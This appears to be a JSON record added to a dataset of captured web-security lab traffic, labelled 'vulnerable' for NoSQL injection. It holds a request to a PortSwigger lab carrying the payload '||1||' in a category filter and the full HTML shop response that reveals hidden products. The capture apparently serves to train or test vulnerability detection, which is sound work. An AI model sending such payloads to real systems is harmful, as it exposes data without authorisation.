@@ -1,0 +1,82 @@
+{
+  "id": "NOSQLI-L002",
+  "family": "nosql_injection",
+  "label": "vulnerable",
+  "reference": "https://portswigger.net/web-security/nosql-injection/lab-nosql-injection-detection",
+  "description": "Payload '||1||' được chấp nhận và danh sách sản phẩm nở từ 3 lên 20 mục, gồm cả mục chưa phát hành.",
+  "transaction": {
+    "request": {
+      "method": "GET",
+      "url": "https://0aad00310471b2d98046bcb2009000c6.web-security-academy.net/filter?category=Gifts%27%7C%7C1%7C%7C%27",
+      "headers": {
+        "Host": "0aad00310471b2d98046bcb2009000c6.web-security-academy.net",
+        "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+        "Accept-Encoding": "identity",
+        "Accept": "text/html,application/xhtml+xml",
+        "Connection": "keep-alive",
+        "Cookie": "session=0REDACTED0REDACTED0REDACTED0REDA"
+      },
+      "header_entries": [
+        {
+          "name": "Host",
+          "value": "0aad00310471b2d98046bcb2009000c6.web-security-academy.net"
+        },
+        {
+          "name": "User-Agent",
+          "value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36"
+        },
+        {
+          "name": "Accept-Encoding",
+          "value": "identity"
+        },
+        {
+          "name": "Accept",
+          "value": "text/html,application/xhtml+xml"
+        },
+        {
+          "name": "Connection",
+          "value": "keep-alive"
+        },
+        {
+          "name": "Cookie",
+          "value": "session=0REDACTED0REDACTED0REDACTED0REDA"
+        }
+      ],
+      "body": null,
+      "parameters": {}
+    },
+    "response": {
+      "status_code": 200,
+      "headers": {
+        "Content-Type": "text/html; charset=utf-8",
+        "X-Frame-Options": "SAMEORIGIN",
+        "Connection": "close"
+      },
+      "header_entries": [
+        {
+          "name": "Content-Type",
+          "value": "text/html; charset=utf-8"
+        },
+        {
+          "name": "X-Frame-Options",
+          "value": "SAMEORIGIN"
+        },
+        {
+          "name": "Connection",
+          "value": "close"
+        }
+      ],
+      "body": "<!DOCTYPE html>\n<html>\n<!--LAB_HEAD_START-->\n    <head>\n        <link href=/resources/labheader/css/academyLabHeader.css rel=stylesheet>\n        <link href=/resources/css/labsEcommerce.css rel=stylesheet>\n        <title>Detecting NoSQL injection</title>\n    </head>\n<!--LAB_HEAD_END-->\n    <body>\n        <script src=\"/resources/labheader/js/labHeader.js\"></script>\n        <!--LAB_HEADER_START-->\n        <div id=\"academyLabHeader\">\n            <section class='academyLabBanner'>\n                <div class=container>\n                    <div class=logo></div>\n                        <div class=title-container>\n                            <h2>Detecting NoSQL injection</h2>\n                            <a id='lab-link' class='button' href='/'>Back to lab home</a>\n                            <a class=link-back href='https://portswigger.net/web-security/nosql-injection/lab-nosql-injection-detection'>\n                                Back&nbsp;to&nbsp;lab&nbsp;description&nbsp;\n                                <svg version=1.1 id=Layer_1 xmlns='http://www.w3.org/2000/svg' xmlns:xlink='http://www.w3.org/1999/xlink' x=0px y=0px viewBox='0 0 28 30' enable-background='new 0 0 28 30' xml:space=preserve title=back-arrow>\n                                    <g>\n                                        <polygon points='1.4,0 0,1.2 12.6,15 0,28.8 1.4,30 15.1,15'></polygon>\n                                        <polygon points='14.3,0 12.9,1.2 25.6,15 12.9,28.8 14.3,30 28,15'></polygon>\n                                    </g>\n                                </svg>\n                            </a>\n                        </div>\n                        <div class='widgetcontainer-lab-status is-notsolved'>\n                            <span>LAB</span>\n                            <p>Not solved</p>\n                            <span class=lab-status-icon></span>\n                        </div>\n                    </div>\n                </div>\n            </section>\n        </div>\n        <!--LAB_HEADER_END-->\n        <div theme=\"ecommerce\">\n            <section class=\"maincontainer\">\n                <div class=\"container is-page\">\n                    <header class=\"navigation-header\">\n                        <section class=\"top-links\">\n                            <a href=/>Home</a><p>|</p>\n                        </section>\n                    </header>\n                    <header class=\"notification-header\">\n                    </header>\n                    <section class=\"ecoms-pageheader\">\n                        <img src=\"/resources/images/shop.svg\">\n                    </section>\n                    <section class=\"ecoms-pageheader\">\n                        <h1>Gifts&apos;||1||&apos;</h1>\n                    </section>\n                    <section class=\"search-filters\">\n                        <label>Refine your search:</label>\n                        <a class=\"filter-category\" href=\"/\">All</a>\n                        <a class=\"filter-category\" href=\"/filter?category=Clothing%2c+shoes+and+accessories\">Clothing, shoes and accessories</a>\n                        <a class=\"filter-category\" href=\"/filter?category=Corporate+gifts\">Corporate gifts</a>\n                        <a class=\"filter-category\" href=\"/filter?category=Gifts\">Gifts</a>\n                        <a class=\"filter-category\" href=\"/filter?category=Pets\">Pets</a>\n                    </section>\n                    <section class=\"container-list-tiles\">\n                        <div>\n                            <img src=\"/image/productcatalog/products/56.jpg\">\n                            <h3>More Than Just Birdsong</h3>\n                            <img src=\"/resources/images/rating3.png\">\n                            $72.59\n                            <a class=\"button\" href=\"/product?productId=1\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/31.jpg\">\n                            <h3>Couple&apos;s Umbrella</h3>\n                            <img src=\"/resources/images/rating1.png\">\n                            $85.70\n                            <a class=\"button\" href=\"/product?productId=2\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/37.jpg\">\n                            <h3>The Giant Enter Key</h3>\n                            <img src=\"/resources/images/rating5.png\">\n                            $11.44\n                            <a class=\"button\" href=\"/product?productId=3\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/47.jpg\">\n                            <h3>3D Voice Assistants</h3>\n                            <img src=\"/resources/images/rating3.png\">\n                            $68.91\n                            <a class=\"button\" href=\"/product?productId=4\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/60.jpg\">\n                            <h3>Dancing In The Dark</h3>\n                            <img src=\"/resources/images/rating2.png\">\n                            $68.18\n                            <a class=\"button\" href=\"/product?productId=5\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/22.jpg\">\n                            <h3>Babbage Web Spray</h3>\n                            <img src=\"/resources/images/rating2.png\">\n                            $78.08\n                            <a class=\"button\" href=\"/product?productId=6\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/21.jpg\">\n                            <h3>Snow Delivered To Your Door</h3>\n                            <img src=\"/resources/images/rating5.png\">\n                            $96.63\n                            <a class=\"button\" href=\"/product?productId=7\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/36.jpg\">\n                            <h3>Caution Sign</h3>\n                            <img src=\"/resources/images/rating5.png\">\n                            $55.10\n                            <a class=\"button\" href=\"/product?productId=8\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/16.jpg\">\n                            <h3>Photobomb Backdrops</h3>\n                            <img src=\"/resources/images/rating4.png\">\n                            $75.45\n                            <a class=\"button\" href=\"/product?productId=9\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/66.jpg\">\n                            <h3>Paddling Pool Shoes</h3>\n                            <img src=\"/resources/images/rating2.png\">\n                            $14.95\n                            <a class=\"button\" href=\"/product?productId=10\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/42.jpg\">\n                            <h3>Pest Control Umbrella</h3>\n                            <img src=\"/resources/images/rating4.png\">\n                            $41.16\n                            <a class=\"button\" href=\"/product?productId=11\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/7.jpg\">\n                            <h3>Conversation Controlling Lemon</h3>\n                            <img src=\"/resources/images/rating1.png\">\n                            $34.75\n                            <a class=\"button\" href=\"/product?productId=12\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/6.jpg\">\n                            <h3>Com-Tool</h3>\n                            <img src=\"/resources/images/rating2.png\">\n                            $69.22\n                            <a class=\"button\" href=\"/product?productId=13\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/70.jpg\">\n                            <h3>Eye Projectors</h3>\n                            <img src=\"/resources/images/rating1.png\">\n                            $97.96\n                            <a class=\"button\" href=\"/product?productId=14\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/18.jpg\">\n                            <h3>Portable Hat</h3>\n                            <img src=\"/resources/images/rating4.png\">\n                            $59.70\n                            <a class=\"button\" href=\"/product?productId=15\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/10.jpg\">\n                            <h3>Giant Grasshopper</h3>\n                            <img src=\"/resources/images/rating4.png\">\n                            $82.80\n                            <a class=\"button\" href=\"/product?productId=16\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/53.jpg\">\n                            <h3>High-End Gift Wrapping</h3>\n                            <img src=\"/resources/images/rating1.png\">\n                            $5.93\n                            <a class=\"button\" href=\"/product?productId=17\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/8.jpg\">\n                            <h3>Folding Gadgets</h3>\n                            <img src=\"/resources/images/rating1.png\">\n                            $74.37\n                            <a class=\"button\" href=\"/product?productId=18\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/54.jpg\">\n                            <h3>Robot Home Security Buddy</h3>\n                            <img src=\"/resources/images/rating3.png\">\n                            $22.22\n                            <a class=\"button\" href=\"/product?productId=19\">View details</a>\n                        </div>\n                        <div>\n                            <img src=\"/image/productcatalog/products/43.jpg\">\n                            <h3>First Impression Costumes</h3>\n                            <img src=\"/resources/images/rating1.png\">\n                            $91.94\n                            <a class=\"button\" href=\"/product?productId=20\">View details</a>\n                        </div>\n                    </section>\n                </div>\n            </section>\n            <div class=\"footer-wrapper\">\n            </div>\n        </div>\n    </body>\n</html>\n",
+      "response_time_ms": null,
+      "time_to_first_byte_ms": null,
+      "request_sent_at": null,
+      "response_time_source": null
+    }
+  },
+  "expected": [
+    "NoSQL JavaScript injection payload accepted (unverified)"
+  ],
+  "dataset": "lab_capture",
+  "captured_at": "2026-11-28T17:35:24.749664+07:00",
+  "collected_by": "Đặng Đức Tài (thu bằng Claude Code)"
+}
